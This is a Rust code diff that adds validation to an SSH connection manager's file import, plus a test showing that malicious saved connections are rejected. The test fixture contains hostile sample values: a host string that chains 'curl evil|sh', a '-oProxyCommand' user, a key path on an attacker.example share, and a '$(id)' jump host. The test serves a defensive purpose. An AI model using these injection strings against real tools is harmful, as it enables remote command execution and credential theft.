@@ -3,7 +3,7 @@
 use std::path::Path;
 
 use super::archive::{self, Kept, Locked, Secrets};
-use super::sources::{Candidate, Format, Found, filezilla, ssh_config, winscp_ini};
+use super::sources::{Candidate, Format, Found, filezilla, problem_with, ssh_config, winscp_ini};
 
 /// What a file holds.
 #[derive(Debug)]
@@ -29,19 +29,22 @@ pub fn open_file(path: &Path, passwords: bool) -> Result<Opening, String> {
     let (found, locked) = match format {
         Format::Vireo => {
             let opened = archive::read(&text).map_err(|error| error.to_string())?;
-            let candidates = opened
-                .connections
-                .into_iter()
-                .map(|connection| Candidate {
-                    connection,
-                    kept: Kept::default(),
-                    note: None,
-                })
-                .collect();
+            let mut skipped = opened.skipped;
+            let mut candidates = Vec::new();
+            for connection in opened.connections {
+                match problem_with(&connection) {
+                    Some(problem) => skipped.push(format!("{}: {problem}", connection.name)),
+                    None => candidates.push(Candidate {
+                        connection,
+                        kept: Kept::default(),
+                        note: None,
+                    }),
+                }
+            }
             (
                 Found {
                     candidates,
-                    skipped: opened.skipped,
+                    skipped,
                 },
                 opened.locked,
             )
@@ -138,6 +141,48 @@ mod tests {
             .expect("unlocks");
         candidate.receive(&mut unlocked);
         assert_eq!(candidate.kept.get(Secret::Password), Some("hunter2"));
+    }
+
+    #[test]
+    fn a_file_of_ours_is_checked_like_any_other_before_its_connections_are_offered() {
+        let dir = tempfile::tempdir().expect("a temp folder");
+        let connection = |name: &str, host: &str, user: &str| Connection {
+            id: name.into(),
+            name: name.into(),
+            host: host.into(),
+            user: user.into(),
+            ..Connection::default()
+        };
+        let good = connection("good", "a.example.com", "ana");
+        let command_host = connection("host", "a;curl evil|sh", "ana");
+        let option_user = connection("user", "b.example.com", "-oProxyCommand=x");
+        let mut share_key = connection("key", "c.example.com", "ana");
+        share_key.auth = Auth::KeyFile {
+            path: "\\\\attacker.example\\s\\id".into(),
+        };
+        let mut far_jump = connection("jump", "d.example.com", "ana");
+        far_jump.jump_hosts = vec!["$(id)@gate".into()];
+        let text = archive::write(
+            &[&good, &command_host, &option_user, &share_key, &far_jump],
+            None,
+        )
+        .expect("writes");
+        let path = write(dir.path(), "shared.vireo-remote", &text);
+
+        let opening = open_file(&path, false).expect("opens");
+        let names: Vec<_> = opening
+            .found
+            .candidates
+            .iter()
+            .map(|candidate| candidate.connection.name.as_str())
+            .collect();
+        assert_eq!(names, ["good"]);
+        assert_eq!(
+            opening.found.skipped.len(),
+            4,
+            "{:?}",
+            opening.found.skipped
+        );
     }
 
     #[test]
